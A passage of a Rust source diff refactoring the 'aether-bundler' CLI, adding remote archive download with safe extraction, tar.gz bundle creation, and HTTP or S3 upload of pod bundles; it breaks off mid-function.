@@ -1,21 +1,37 @@
 #![allow(unused_parens)]
 
+use std::collections::HashMap;
 use std::env;
 use std::fs;
 use std::path::{Path, PathBuf};
 use std::process::{Command, Stdio};
-use std::collections::HashMap;
-use webergency_stack_core::codec::{ConfigValue, ToJson, FromJson};
-use webergency_stack_core::storage::s3::S3Client;
+use std::time::Duration;
+
+use aether_common::npm::{NpmClient, load_tls_config_from_ca_bundle_env};
+use aether_common::system::{
+    AetherConfig, HttpStorageConfig, S3StorageConfig, StorageTarget, VpnSandboxConfig,
+    get_config_path, reject_sftp_upload_arg, sftp_retirement_error,
+    validate_storage_target_supported,
+};
+use webergency_stack_core::codec::compress::deflate::GzipEncoder;
+use webergency_stack_core::codec::{ConfigValue, FromJson, ToJson};
+use webergency_stack_core::net::http::HttpClient;
+use webergency_stack_core::net::tls::TlsClientConfig;
+use webergency_stack_core::storage::archive::{
+    ArchiveExtractOptions, ArchiveLimits, TarStreamWriter, safe_extract_tar_gz_file_with_options,
+    safe_extract_zip_file_with_options,
+};
+use webergency_stack_core::storage::s3::{S3Client, S3Config};
+
+const REMOTE_ARCHIVE_MAX_BYTES: usize = 512 * 1024 * 1024;
 
 #[derive(Debug, Clone, Default)]
-struct PackageJson
-{
-    name        : Option<String>,
-    version     : Option<String>,
-    main        : Option<String>,
-    container   : Option<ContainerConfig>,
-    scripts     : Option<HashMap<String, String>>
+struct PackageJson {
+    name: Option<String>,
+    version: Option<String>,
+    main: Option<String>,
+    container: Option<ContainerConfig>,
+    scripts: Option<HashMap<String, String>>,
 }
 
 impl ToJson for PackageJson {
@@ -43,11 +59,10 @@ impl FromJson for PackageJson {
 }
 
 #[derive(Debug, Clone, Default)]
-struct VpnConfig
-{
-    interface   : Option<String>,
-    allowed_ips : Option<Vec<String>>,
-    ips         : Option<Vec<String>>
+struct VpnConfig {
+    interface: Option<String>,
+    allowed_ips: Option<Vec<String>>,
+    ips: Option<Vec<String>>,
 }
 
 impl ToJson for VpnConfig {
@@ -62,7 +77,9 @@ impl ToJson for VpnConfig {
 
 impl FromJson for VpnConfig {
     fn from_json(val: &ConfigValue) -> Result<Self, webergency_stack_core::error::CodecError> {
-        let allowed_ips = val.get_as_opt("allowedIPs")?.or_else(|| val.get_as_opt("allowedIps").ok().flatten());
+        let allowed_ips = val
+            .get_as_opt("allowedIPs")?
+            .or_else(|| val.get_as_opt("allowedIps").ok().flatten());
         Ok(Self {
             interface: val.get_as_opt("interface")?,
             allowed_ips,
@@ -71,45 +88,19 @@ impl FromJson for VpnConfig {
     }
 }
 
-#[derive(Debug, Clone)]
-struct VpnSandboxConfig
-{
-    interface   : String,
-    allowed_ips : Vec<String>
-}
-
-impl ToJson for VpnSandboxConfig {
-    fn to_json(&self) -> ConfigValue {
-        webergency_stack_core::json!({
-            "interface": self.interface,
-            "allowedIPs": self.allowed_ips
-        })
-    }
-}
-
-impl FromJson for VpnSandboxConfig {
-    fn from_json(val: &ConfigValue) -> Result<Self, webergency_stack_core::error::CodecError> {
-        Ok(Self {
-            interface: val.get_as("interface")?,
-            allowed_ips: val.get_as_or("allowedIPs", val.get_as_or("allowed_ips", Vec::new())),
-        })
-    }
-}
-
 #[derive(Debug, Clone, Default)]
-struct ContainerConfig
-{
-    runtime         : Option<String>,
-    web_build_dir   : Option<String>,
-    allowed_domains : Option<Vec<String>>,
-    domains         : Option<Vec<String>>,
-    allowed_ips     : Option<Vec<String>>,
-    ips             : Option<Vec<String>>,
-    ports           : Option<HashMap<String, String>>,
-    image           : Option<String>,
-    command         : Option<ConfigValue>,
-    entrypoint      : Option<ConfigValue>,
-    vpn             : Option<VpnConfig>
+struct ContainerConfig {
+    runtime: Option<String>,
+    web_build_dir: Option<String>,
+    allowed_domains: Option<Vec<String>>,
+    domains: Option<Vec<String>>,
+    allowed_ips: Option<Vec<String>>,
+    ips: Option<Vec<String>>,
+    ports: Option<HashMap<String, String>>,
+    image: Option<String>,
+    command: Option<ConfigValue>,
+    entrypoint: Option<ConfigValue>,
+    vpn: Option<VpnConfig>,
 }
 
 impl ToJson for ContainerConfig {
@@ -132,9 +123,15 @@ impl ToJson for ContainerConfig {
 
 impl FromJson for ContainerConfig {
     fn from_json(val: &ConfigValue) -> Result<Self, webergency_stack_core::error::CodecError> {
-        let allowed_ips = val.get_as_opt("allowedIPs")?.or_else(|| val.get_as_opt("allowedIps").ok().flatten());
-        let allowed_domains = val.get_as_opt("allowedDomains")?.or_else(|| val.get_as_opt("allowed_domains").ok().flatten());
-        let web_build_dir = val.get_as_opt("webBuildDir")?.or_else(|| val.get_as_opt("web_build_dir").ok().flatten());
+        let allowed_ips = val
+            .get_as_opt("allowedIPs")?
+            .or_else(|| val.get_as_opt("allowedIps").ok().flatten());
+        let allowed_domains = val
+            .get_as_opt("allowedDomains")?
+            .or_else(|| val.get_as_opt("allowed_domains").ok().flatten());
+        let web_build_dir = val
+            .get_as_opt("webBuildDir")?
+            .or_else(|| val.get_as_opt("web_build_dir").ok().flatten());
 
         let ports = if let Some(ports_val) = val.get_flexible("ports") {
             if let Some(obj) = ports_val.as_object() {
@@ -168,41 +165,48 @@ impl FromJson for ContainerConfig {
     }
 }
 
-fn json_value_as_string( v: &ConfigValue ) -> Option<String>
-{
-    if let Some( s ) = v.as_str() { return Some( s.to_string() ); }
-    if let Some( n ) = v.as_i64() { return Some( n.to_string() ); }
-    if let Some( n ) = v.as_u64() { return Some( n.to_string() ); }
-    if let Some( n ) = v.as_f64()
-    {
-        if n.fract() == 0.0 { return Some( ( n as i64 ).to_string() ); }
-        return Some( n.to_string() );
+fn json_value_as_string(v: &ConfigValue) -> Option<String> {
+    if let Some(s) = v.as_str() {
+        return Some(s.to_string());
+    }
+    if let Some(n) = v.as_i64() {
+        return Some(n.to_string());
+    }
+    if let Some(n) = v.as_u64() {
+        return Some(n.to_string());
+    }
+    if let Some(n) = v.as_f64() {
+        if n.fract() == 0.0 {
+            return Some((n as i64).to_string());
+        }
+        return Some(n.to_string());
     }
     None
 }
 
-fn parse_container_config_from_manifest( parsed: &ConfigValue, source: &str ) -> Result<ContainerConfig, String>
-{
-    let cfg_val = parsed.get( "container" ).unwrap_or( parsed );
-    ContainerConfig::from_json( cfg_val )
-        .map_err( |e| format!( "Error interpreting container config in {}: {}", source, e ) )
+fn parse_container_config_from_manifest(
+    parsed: &ConfigValue,
+    source: &str,
+) -> Result<ContainerConfig, String> {
+    let cfg_val = parsed.get("container").unwrap_or(parsed);
+    ContainerConfig::from_json(cfg_val)
+        .map_err(|e| format!("Error interpreting container config in {}: {}", source, e))
 }
 
 #[derive(Debug)]
 #[allow(dead_code)]
-struct SandboxConfig
-{
-    id          : String,
-    name        : String,
-    package     : Option<String>,
-    version     : String,
-    image       : String,
-    command     : Vec<String>,
-    domains     : Vec<String>,
-    ips         : Vec<String>,
-    ports       : HashMap<String, String>,
-    vpn         : Option<VpnSandboxConfig>,
-    sandbox_id  : u32,
+struct SandboxConfig {
+    id: String,
+    name: String,
+    package: Option<String>,
+    version: String,
+    image: String,
+    command: Vec<String>,
+    domains: Vec<String>,
+    ips: Vec<String>,
+    ports: HashMap<String, String>,
+    vpn: Option<VpnSandboxConfig>,
+    sandbox_id: u32,
 }
 
 impl ToJson for SandboxConfig {
@@ -210,691 +214,794 @@ impl ToJson for SandboxConfig {
         let mut map = std::collections::BTreeMap::new();
         map.insert("id".to_string(), self.id.to_json());
         map.insert("name".to_string(), self.name.to_json());
-        if let Some(ref p) = self.package { map.insert("package".to_string(), p.to_json()); }
+        if let Some(ref p) = self.package {
+            map.insert("package".to_string(), p.to_json());
+        }
         map.insert("version".to_string(), self.version.to_json());
         map.insert("image".to_string(), self.image.to_json());
         map.insert("command".to_string(), self.command.to_json());
         map.insert("domains".to_string(), self.domains.to_json());
         map.insert("ips".to_string(), self.ips.to_json());
-        if !self.ports.is_empty() { map.insert("ports".to_string(), self.ports.to_json()); }
-        if let Some(ref v) = self.vpn { map.insert("vpn".to_string(), v.to_json()); }
+        if !self.ports.is_empty() {
+            map.insert("ports".to_string(), self.ports.to_json());
+        }
+        if let Some(ref v) = self.vpn {
+            map.insert("vpn".to_string(), v.to_json());
+        }
         map.insert("sandboxId".to_string(), self.sandbox_id.to_json());
         ConfigValue::Object(map)
     }
 }
 
-#[derive(Debug, Clone)]
-struct NpmRegistryConfig
-{
-    url     : String,
-    token   : Option<String>
+#[derive(Clone, Default)]
+struct BundlerRuntimeOptions {
+    config_override: Option<AetherConfig>,
+    tls_config: Option<TlsClientConfig>,
+    use_env_npm_token: bool,
 }
 
-impl FromJson for NpmRegistryConfig {
-    fn from_json(val: &ConfigValue) -> Result<Self, webergency_stack_core::error::CodecError> {
-        Ok(Self {
-            url: val.get_as("url")?,
-            token: val.get_as_opt("token")?,
-        })
-    }
-}
-
-#[derive(Debug, Clone)]
-struct NpmConfig
-{
-    registries      : Option<HashMap<String, NpmRegistryConfig>>,
-    organizations   : Option<HashMap<String, String>>,
-}
-
-impl FromJson for NpmConfig {
-    fn from_json(val: &ConfigValue) -> Result<Self, webergency_stack_core::error::CodecError> {
-        Ok(Self {
-            registries: val.get_as_opt("registries")?,
-            organizations: val.get_as_opt("organizations")?,
-        })
-    }
-}
-
-#[derive(Debug, Clone)]
-struct S3Config
-{
-    endpoint            : String,
-    bucket              : String,
-    region              : String,
-    access_key_id       : String,
-    secret_access_key   : String
-}
-
-impl FromJson for S3Config {
-    fn from_json(val: &ConfigValue) -> Result<Self, webergency_stack_core::error::CodecError> {
-        Ok(Self {
-            endpoint: val.get_as("endpoint")?,
-            bucket: val.get_as("bucket")?,
-            region: val.get_as("region")?,
-            access_key_id: val.get_as_or("accessKeyId", val.get_as_or("access_key_id", String::new())),
-            secret_access_key: val.get_as_or("secretAccessKey", val.get_as_or("secret_access_key", String::new())),
-        })
-    }
-}
-
-#[derive(Debug, Clone)]
-struct SftpConfig
-{
-    host        : String,
-    port        : Option<u16>,
-    username    : String,
-    password    : Option<String>,
-    path        : Option<String>
-}
-
-impl FromJson for SftpConfig {
-    fn from_json(val: &ConfigValue) -> Result<Self, webergency_stack_core::error::CodecError> {
-        Ok(Self {
-            host: val.get_as("host")?,
-            port: val.get_as_opt("port")?,
-            username: val.get_as("username")?,
-            password: val.get_as_opt("password")?,
-            path: val.get_as_opt("path")?,
-        })
-    }
-}
-
-#[derive(Debug, Clone)]
-struct HttpConfig
-{
-    url     : String,
-    method  : Option<String>,
-    headers : Option<HashMap<String, String>>
-}
-
-impl FromJson for HttpConfig {
-    fn from_json(val: &ConfigValue) -> Result<Self, webergency_stack_core::error::CodecError> {
-        Ok(Self {
-            url: val.get_as("url")?,
-            method: val.get_as_opt("method")?,
-            headers: val.get_as_opt("headers")?,
-        })
-    }
-}
-
-#[derive(Debug, Clone)]
-enum StorageTarget
-{
-    S3( S3Config ),
-    Sftp( SftpConfig ),
-    Http( HttpConfig )
-}
-
-impl FromJson for StorageTarget {
-    fn from_json(val: &ConfigValue) -> Result<Self, webergency_stack_core::error::CodecError> {
-        let t = val.get_as_or("type", String::new()).to_lowercase();
-        match t.as_str() {
-            "s3" => S3Config::from_json(val).map(StorageTarget::S3),
-            "sftp" => SftpConfig::from_json(val).map(StorageTarget::Sftp),
-            "http" => HttpConfig::from_json(val).map(StorageTarget::Http),
-            other => Err(format!("Unknown storage target type: {}", other).into()),
+impl BundlerRuntimeOptions {
+    fn standard() -> Self {
+        Self {
+            config_override: None,
+            tls_config: None,
+            use_env_npm_token: true,
         }
     }
-}
 
-#[derive(Debug, Clone)]
-struct AetherConfig
-{
-    npm                 : Option<NpmConfig>,
-    storage             : Option<HashMap<String, StorageTarget>>
-}
-
-impl FromJson for AetherConfig {
-    fn from_json(val: &ConfigValue) -> Result<Self, webergency_stack_core::error::CodecError> {
-        Ok(Self {
-            npm: val.get_as_opt("npm")?,
-            storage: val.get_as_opt("storage")?,
-        })
+    fn effective_tls_config(&self) -> Result<Option<TlsClientConfig>, String> {
+        if let Some(ref cfg) = self.tls_config {
+            return Ok(Some(cfg.clone()));
+        }
+        load_tls_config_from_ca_bundle_env()
     }
 }
 
-fn build_cli_app() -> webergency_stack_core::cli::CliApp
-{
+fn build_cli_app() -> webergency_stack_core::cli::CliApp {
     use webergency_stack_core::cli::{ArgSpec, CliApp, CommandSpec, FlagSpec};
 
     CliApp::new(
         "aether-bundler",
         "Aether Bundler",
-        env!( "CARGO_PKG_VERSION" ),
+        env!("CARGO_PKG_VERSION"),
         "Package Aether Pod Applications & Build Container Images",
     )
-    .with_global_flag( FlagSpec::value(
+    .with_global_flag(FlagSpec::value(
         None,
         "name",
         "name",
         "Name of the pod instance folder and config (mandatory)",
-    ) )
-    .with_global_flag( FlagSpec::value(
+    ))
+    .with_global_flag(FlagSpec::value(
         None,
         "id",
         "id",
         "Explicit instance ID (auto-generated if omitted)",
-    ) )
-    .with_global_flag( FlagSpec::value(
+    ))
+    .with_global_flag(FlagSpec::value(
         None,
         "instances-path",
         "path",
         "Override the default destination folder for the instance",
-    ) )
-    .with_global_flag( FlagSpec::value(
+    ))
+    .with_global_flag(FlagSpec::value(
         None,
         "image-name",
         "name",
         "Override the tag of the built container image",
-    ) )
-    .with_global_flag( FlagSpec::value(
+    ))
+    .with_global_flag(FlagSpec::value(
         None,
         "upload",
         "target",
-        "Upload the bundled pod package to the specified storage target",
-    ) )
-    .with_global_flag( FlagSpec::boolean(
+        "Upload the bundled pod package to the specified storage target (\"s3\" or \"http\")",
+    ))
+    .with_global_flag(FlagSpec::value(
+        None,
+        "config",
+        "path",
+        "Explicit path to aether.yml / .aether configuration file",
+    ))
+    .with_global_flag(FlagSpec::boolean(
         None,
         "overwrite",
         "Overwrite existing Dockerfile if it exists (never overwrites aether.docker)",
-    ) )
-    .with_global_flag( FlagSpec::boolean(
+    ))
+    .with_global_flag(FlagSpec::boolean(
         None,
         "export-image",
         "Export and include the container image tarball in the upload bundle",
-    ) )
-    .with_global_flag( FlagSpec::boolean(
+    ))
+    .with_global_flag(FlagSpec::boolean(
         None,
         "no-build",
         "Skip compiling the container image locally",
-    ) )
-    .with_global_flag( FlagSpec::boolean(
+    ))
+    .with_global_flag(FlagSpec::boolean(
         None,
         "keep-tmp",
         "Keep temporary build directory on exit (for debugging remote sources)",
-    ) )
+    ))
     .with_command(
         CommandSpec::new(
             "bundle",
             "Bundle a project directory, git URL, archive, or npm package into an Aether instance",
         )
-        .with_category( "Packaging" )
+        .with_category("Packaging")
         .with_description(
             "Reads aether.yaml / package.json container config, auto-detects the JavaScript runtime (Node.js, Bun, or Deno), generates or uses aether.docker / Dockerfile, builds the container image, and writes the instance config.",
         )
-        .with_arg( ArgSpec::optional(
+        .with_arg(ArgSpec::optional(
             "source",
             "Project directory, git URL, archive URL, or npm package spec (defaults to '.')",
-        ) )
-        .with_example( "aether-bundler . --name my-service" )
-        .with_example( "aether-bundler @scope/pkg@1.2.0 --name my-service --instances-path /var/lib/aether/instances" ),
+        ))
+        .with_example("aether-bundler . --name my-service")
+        .with_example(
+            "aether-bundler @scope/pkg@1.2.0 --name my-service --instances-path /var/lib/aether/instances",
+        ),
     )
     .with_command(
         CommandSpec::new(
             "completions",
             "Generate shell completion script (bash, zsh, fish)",
         )
-        .with_category( "Utilities" )
-        .with_arg( ArgSpec::required( "shell", "Target shell (bash, zsh, fish)" ) ),
+        .with_category("Utilities")
+        .with_arg(ArgSpec::required(
+            "shell",
+            "Target shell (bash, zsh, fish)",
+        )),
     )
 }
 
-fn show_help()
-{
-    print!( "{}", build_cli_app().render_general_help() );
+fn show_help() {
+    print!("{}", build_cli_app().render_general_help());
 }
 
 /// Prefer package-authored `aether.docker`, then `Dockerfile`.
-fn resolve_dockerfile_path( dir: &Path ) -> PathBuf
-{
-    let aether_docker = dir.join( "aether.docker" );
-
-    if( aether_docker.exists() )
-    {
+fn resolve_dockerfile_path(dir: &Path) -> PathBuf {
+    let aether_docker = dir.join("aether.docker");
+    if aether_docker.exists() {
         return aether_docker;
     }
-
-    dir.join( "Dockerfile" )
+    dir.join("Dockerfile")
 }
 
-fn find_package_json_dir( root: &Path ) -> Option<PathBuf>
-{
-    if root.join( "aether.yaml" ).exists() || root.join( "aether.yml" ).exists() || root.join( "package.json" ).exists()
-    {
-        return Some( root.to_path_buf() );
+fn has_project_manifest(dir: &Path) -> bool {
+    dir.join("aether.yaml").exists()
+        || dir.join("aether.yml").exists()
+        || dir.join("package.json").exists()
+}
+
+fn find_package_json_dir(root: &Path) -> Option<PathBuf> {
+    if has_project_manifest(root) {
+        return Some(root.to_path_buf());
     }
 
-    if let Ok( entries ) = fs::read_dir( root )
-    {
-        for entry in entries.flatten()
-        {
+    if let Ok(entries) = fs::read_dir(root) {
+        for entry in entries.flatten() {
             let path = entry.path();
-
-            if path.is_dir()
-                && (path.join( "aether.yaml" ).exists() || path.join( "aether.yml" ).exists() || path.join( "package.json" ).exists())
-                {
-                    return Some( path );
-                }
+            if path.is_dir() && has_project_manifest(&path) {
+                return Some(path);
+            }
         }
     }
 
     None
 }
 
-fn find_instances_dir() -> Option<PathBuf>
-{
-    let current = env::current_dir().ok()?;
-    let path1 = current.join( "sandbox" ).join( "instances" );
+/// Unwraps a single top-level wrapper directory (e.g. GitHub release archives `repo-main/...`)
+/// when the root directory itself holds only that single directory and no manifest.
+fn unwrap_single_wrapper_dir(extract_dir: &Path) -> PathBuf {
+    if has_project_manifest(extract_dir) {
+        return extract_dir.to_path_buf();
+    }
+    let Ok(entries) = fs::read_dir(extract_dir) else {
+        return extract_dir.to_path_buf();
+    };
+    let mut dirs = Vec::new();
+    for entry in entries.flatten() {
+        let p = entry.path();
+        if p.is_dir() {
+            dirs.push(p);
+        } else {
+            return extract_dir.to_path_buf();
+        }
+    }
+    if dirs.len() == 1 {
+        dirs.into_iter().next().unwrap()
+    } else {
+        extract_dir.to_path_buf()
+    }
+}
 
-    if( path1.exists() ){ return Some( path1 ) }
+fn find_instances_dir() -> Option<PathBuf> {
+    let Ok(current) = env::current_dir() else {
+        return None;
+    };
 
-    let path2 = current.join( ".." ).join( "sandbox" ).join( "instances" );
+    let path1 = current.join("sandbox").join("instances");
+    if path1.exists() {
+        return Some(path1);
+    }
 
-    if( path2.exists() ){ return Some( path2 ) }
+    let path2 = current.join("..").join("sandbox").join("instances");
+    if path2.exists() {
+        return Some(path2);
+    }
 
-    let path3 = current.join( ".." ).join( ".." ).join( "sandbox" ).join( "instances" );
-
-    if( path3.exists() ){ return Some( path3 ) }
+    let path3 = current
+        .join("..")
+        .join("..")
+        .join("sandbox")
+        .join("instances");
+    if path3.exists() {
+        return Some(path3);
+    }
 
     None
 }
 
-fn load_aether_config() -> Option<AetherConfig>
-{
-    let system_path = PathBuf::from( "/etc/aether/aether.yml" );
-    if( system_path.exists() )
-        && let Ok( content ) = fs::read_to_string( &system_path )
-            && let Ok( config ) = aether_common::system::yaml::from_yaml_str( &content )
-            {
-                return Some( config );
-            }
+fn load_aether_config_from_file(path: &Path) -> Result<AetherConfig, String> {
+    let content = fs::read_to_string(path)
+        .map_err(|e| format!("Failed reading config file {:?}: {}", path, e))?;
+    aether_common::system::yaml::from_yaml_str(&content)
+        .map_err(|e| format!("Failed parsing config file {:?}: {}", path, e))
+}
 
-    if let Ok( current ) = env::current_dir()
+fn load_aether_config(explicit_path: Option<&Path>) -> Result<Option<AetherConfig>, String> {
+    if let Some(path) = explicit_path {
+        return load_aether_config_from_file(path).map(Some);
+    }
+
+    let configured_path = get_config_path();
+    if configured_path.exists()
+        && let Ok(content) = fs::read_to_string(&configured_path)
+        && let Ok(config) = aether_common::system::yaml::from_yaml_str(&content)
     {
-        let mut path = current.clone();
+        return Ok(Some(config));
+    }
 
-        loop
-        {
-            let config_path = path.join( ".aether" );
-
-            if( config_path.exists() )
-                && let Ok( content ) = fs::read_to_string( &config_path )
-                    && let Ok( config ) = aether_common::system::yaml::from_yaml_str( &content )
-                    {
-                        return Some( config );
-                    }
-
-            if( !path.pop() )
+    if let Ok(current) = env::current_dir() {
+        let mut path = current;
+        loop {
+            let config_path = path.join(".aether");
+            if config_path.exists()
+                && let Ok(content) = fs::read_to_string(&config_path)
+                && let Ok(config) = aether_common::system::yaml::from_yaml_str(&content)
             {
+                return Ok(Some(config));
+            }
+            if !path.pop() {
                 break;
             }
         }
     }
 
-    if let Ok( home ) = env::var( "HOME" )
-    {
-        let path = PathBuf::from( home ).join( ".aether" );
-
-        if( path.exists() )
-            && let Ok( content ) = fs::read_to_string( &path )
-                && let Ok( config ) = aether_common::system::yaml::from_yaml_str( &content )
-                {
-                    return Some( config );
-                }
-    }
-
-    None
-}
-
-fn generate_npmrc_content( scope: &str, reg: &NpmRegistryConfig ) -> String
-{
-    let mut content = String::new();
-
-    if( scope == "default" )
-    {
-        content.push_str( &format!( "registry={}\n", reg.url ));
-    }
-    else
-    {
-        content.push_str( &format!( "{}:registry={}\n", scope, reg.url ));
-    }
-
-    if let Some( ref token ) = reg.token
-    {
-        let host_part = if let Some( start ) = reg.url.find( "://" )
+    if let Ok(home) = env::var("HOME") {
+        let path = PathBuf::from(home).join(".aether");
+        if path.exists()
+            && let Ok(content) = fs::read_to_string(&path)
+            && let Ok(config) = aether_common::system::yaml::from_yaml_str(&content)
         {
-            &reg.url[start + 3..]
+            return Ok(Some(config));
         }
-        else
-        {
-            &reg.url
-        };
-
-        let host_clean = host_part.trim_end_matches( '/' );
-        content.push_str( &format!( "//{}/:_authToken={}\n", host_clean, token ));
     }
 
-    content
+    Ok(None)
 }
 
-fn run_bundler( args: &[String], temp_dir_to_clean: &mut Option<PathBuf> ) -> Result<(), String>
-{
+#[derive(Debug, Clone, Copy, PartialEq, Eq)]
+enum RemoteArchiveKind {
+    Zip,
+    TarGz,
+}
+
+fn detect_remote_archive_kind(source: &str) -> Option<RemoteArchiveKind> {
+    let without_query = source.split(['?', '#']).next().unwrap_or(source);
+    let lower = without_query.to_ascii_lowercase();
+    if lower.ends_with(".zip") {
+        Some(RemoteArchiveKind::Zip)
+    } else if lower.ends_with(".tar.gz") || lower.ends_with(".tgz") {
+        Some(RemoteArchiveKind::TarGz)
+    } else {
+        None
+    }
+}
+
+fn download_and_extract_remote_archive(
+    source_url: &str,
+    kind: RemoteArchiveKind,
+    tmp_path: &Path,
+    tls_config: Option<TlsClientConfig>,
+) -> Result<PathBuf, String> {
+    let archive_name = match kind {
+        RemoteArchiveKind::Zip => "archive.zip",
+        RemoteArchiveKind::TarGz => "archive.tgz",
+    };
+    let archive_path = tmp_path.join(archive_name);
+    let extract_root = tmp_path.join("extracted");
+    fs::create_dir_all(&extract_root)
+        .map_err(|e| format!("Failed creating archive extraction directory: {}", e))?;
+
+    let mut client = HttpClient::new()
+        .with_timeout(Duration::from_secs(120))
+        .with_max_response_body_bytes(REMOTE_ARCHIVE_MAX_BYTES);
+    if let Some(tls_cfg) = tls_config {
+        client = client.with_tls_config(tls_cfg);
+    }
+
+    let download_res = (|| -> Result<(), String> {
+        let mut archive_file = fs::File::create(&archive_path)
+            .map_err(|e| format!("Failed creating temporary archive file: {}", e))?;
+        let status = client
+            .get_to_writer(source_url, &[], &mut archive_file)
+            .map_err(|e| format!("Failed to download remote archive '{}': {}", source_url, e))?;
+        if !(200..300).contains(&status) {
+            return Err(format!(
+                "Failed to download remote archive '{}': HTTP status {}",
+                source_url, status
+            ));
+        }
+        Ok(())
+    })();
+
+    if let Err(e) = download_res {
+        let _ = fs::remove_file(&archive_path);
+        return Err(e);
+    }
+
+    let extract_opts = ArchiveExtractOptions::default()
+        .with_strip_components(0)
+        .with_preserve_permissions(true)
+        .with_limits(ArchiveLimits::default());
+
+    let extract_res = match kind {
+        RemoteArchiveKind::Zip => {
+            safe_extract_zip_file_with_options(&archive_path, &extract_root, extract_opts)
+                .map_err(|e| format!("Failed to extract zip archive: {}", e))
+        }
+        RemoteArchiveKind::TarGz => {
+            safe_extract_tar_gz_file_with_options(&archive_path, &extract_root, extract_opts)
+                .map_err(|e| format!("Failed to extract tar.gz archive: {}", e))
+        }
+    };
+
+    let _ = fs::remove_file(&archive_path);
+    extract_res?;
+
+    Ok(unwrap_single_wrapper_dir(&extract_root))
+}
+
+/// Streams `instance_dir` into a gzip-compressed POSIX UStar/PAX `.tar.gz` archive rooted at
+/// `<instance_id>/...` with bounded memory and `0o755` executable permission preservation.
+fn create_pod_bundle_tar_gz(
+    instance_id: &str,
+    instance_dir: &Path,
+    bundle_path: &Path,
+) -> Result<(), String> {
+    let write_res = (|| -> Result<(), String> {
+        let out_file = fs::File::create(bundle_path)
+            .map_err(|e| format!("Failed creating bundle archive {:?}: {}", bundle_path, e))?;
+        let gz = GzipEncoder::new(out_file)
+            .map_err(|e| format!("Failed initializing gzip stream: {}", e))?;
+        let mut tar = TarStreamWriter::new(gz);
+        tar.append_dir(instance_id, 0o755)
+            .map_err(|e| format!("Failed writing bundle root entry: {}", e))?;
+        tar.append_dir_all(instance_id, instance_dir)
+            .map_err(|e| format!("Failed streaming instance files into tar archive: {}", e))?;
+        let gz = tar
+            .finish()
+            .map_err(|e| format!("Failed finalizing tar archive: {}", e))?;
+        let out_file = gz
+            .finish()
+            .map_err(|e| format!("Failed finalizing gzip archive: {}", e))?;
+        out_file
+            .sync_all()
+            .map_err(|e| format!("Failed syncing bundle archive to disk: {}", e))?;
+        Ok(())
+    })();
+
+    if write_res.is_err() {
+        let _ = fs::remove_file(bundle_path);
+    }
+    write_res
+}
+
+fn upload_bundle_http(
+    http: &HttpStorageConfig,
+    bundle_path: &Path,
+    tls_config: Option<TlsClientConfig>,
+) -> Result<(), String> {
+    let mut bundle_file = fs::File::open(bundle_path)
+        .map_err(|e| format!("Failed opening bundle {:?} for upload: {}", bundle_path, e))?;
+    let content_length = bundle_file
+        .metadata()
+        .map_err(|e| format!("Failed inspecting bundle size: {}", e))?
+        .len();
+
+    let mut client = HttpClient::new().with_timeout(Duration::from_secs(300));
+    if let Some(tls_cfg) = tls_config {
+        client = client.with_tls_config(tls_cfg);
+    }
+
+    let mut owned_headers: Vec<(String, String)> = Vec::new();
+    let has_content_type = http
+        .headers
+        .as_ref()
+        .map(|h| h.keys().any(|k| k.eq_ignore_ascii_case("content-type")))
+        .unwrap_or(false);
+    if !has_content_type {
+        owned_headers.push(("Content-Type".to_string(), "application/gzip".to_string()));
+    }
+
+    let has_auth_header = http
+        .headers
+        .as_ref()
+        .map(|h| h.keys().any(|k| k.eq_ignore_ascii_case("authorization")))
+        .unwrap_or(false);
+    if !has_auth_header
+        && let Some(ref tok) = http.token
+        && !tok.trim().is_empty()
+    {
+        owned_headers.push((
+            "Authorization".to_string(),
+            format!("Bearer {}", tok.trim()),
+        ));
+    }
+
+    if let Some(ref extra) = http.headers {
+        for (k, v) in extra {
+            owned_headers.push((k.clone(), v.clone()));
+        }
+    }
+
+    let header_refs: Vec<(&str, &str)> = owned_headers
+        .iter()
+        .map(|(k, v)| (k.as_str(), v.as_str()))
+        .collect();
+
+    let method = http.method.as_deref().unwrap_or("PUT").trim();
+    let resp = if method.eq_ignore_ascii_case("PUT") {
+        client
+            .put_reader_seekable(&http.url, &header_refs, content_length, &mut bundle_file)
+            .map_err(|e| format!("HTTP PUT upload failed: {}", e))?
+    } else if method.eq_ignore_ascii_case("POST") {
+        client
+            .post_reader_seekable(&http.url, &header_refs, content_length, &mut bundle_file)
+            .map_err(|e| format!("HTTP POST upload failed: {}", e))?
+    } else {
+        return Err(format!(
+            "Unsupported HTTP storage upload method '{}' (supported: PUT, POST)",
+            method
+        ));
+    };
+
+    if !resp.is_success() {
+        let detail = resp.text().unwrap_or_default();
+        return Err(format!(
+            "HTTP upload failed with status {} ({})",
+            resp.status(),
+            detail.trim()
+        ));
+    }
+
+    Ok(())
+}
+
+fn upload_bundle_s3(
+    s3: &S3StorageConfig,
+    bundle_filename: &str,
+    bundle_path: &Path,
+    tls_config: Option<TlsClientConfig>,
+) -> Result<(), String> {
+    let s3_cfg = S3Config::new(
+        &s3.endpoint,
+        &s3.bucket,
+        &s3.region,
+        &s3.access_key_id,
+        &s3.secret_access_key,
+    )
+    .with_path_style(s3.path_style);
+
+    let mut client = S3Client::from_config(s3_cfg);
+    if let Some(tls_cfg) = tls_config {
+        client = client.with_tls_config(tls_cfg);
+    }
+
+    client
+        .put_object_file(bundle_filename, "application/gzip", bundle_path)
+        .map_err(|e| format!("S3 upload failed: {}", e))
+}
+
+fn run_bundler(args: &[String], temp_dir_to_clean: &mut Option<PathBuf>) -> Result<(), String> {
+    run_bundler_with_options(args, temp_dir_to_clean, &BundlerRuntimeOptions::standard())
+}
+
+fn run_bundler_with_options(
+    args: &[String],
+    temp_dir_to_clean: &mut Option<PathBuf>,
+    rt_opts: &BundlerRuntimeOptions,
+) -> Result<(), String> {
     let parsed = webergency_stack_core::cli::CliArgs::parse_from_index(
         args,
         1,
         &["overwrite", "export-image", "no-build", "keep-tmp"],
     );
 
-    let overwrite = parsed.has_flag( "overwrite" );
-    let export_image = parsed.has_flag( "export-image" );
-    let no_build = parsed.has_flag( "no-build" );
+    let overwrite = parsed.has_flag("overwrite");
+    let export_image = parsed.has_flag("export-image");
+    let no_build = parsed.has_flag("no-build");
 
-    if parsed.has_flag( "upload" ) && parsed.flag( "upload" ).is_none()
-    {
-        return Err( "Missing value for --upload flag".to_string() );
+    if parsed.has_flag("upload") && parsed.flag("upload").is_none() {
+        return Err("Missing value for --upload flag".to_string());
     }
-    let upload_target = parsed.flag( "upload" ).map( |s| s.to_string() );
+    let upload_target = parsed.flag("upload").map(|s| s.to_string());
 
-    if parsed.has_flag( "instances-path" ) && parsed.flag( "instances-path" ).is_none()
-    {
-        return Err( "Missing value for --instances-path flag".to_string() );
+    if parsed.has_flag("config") && parsed.flag("config").is_none() {
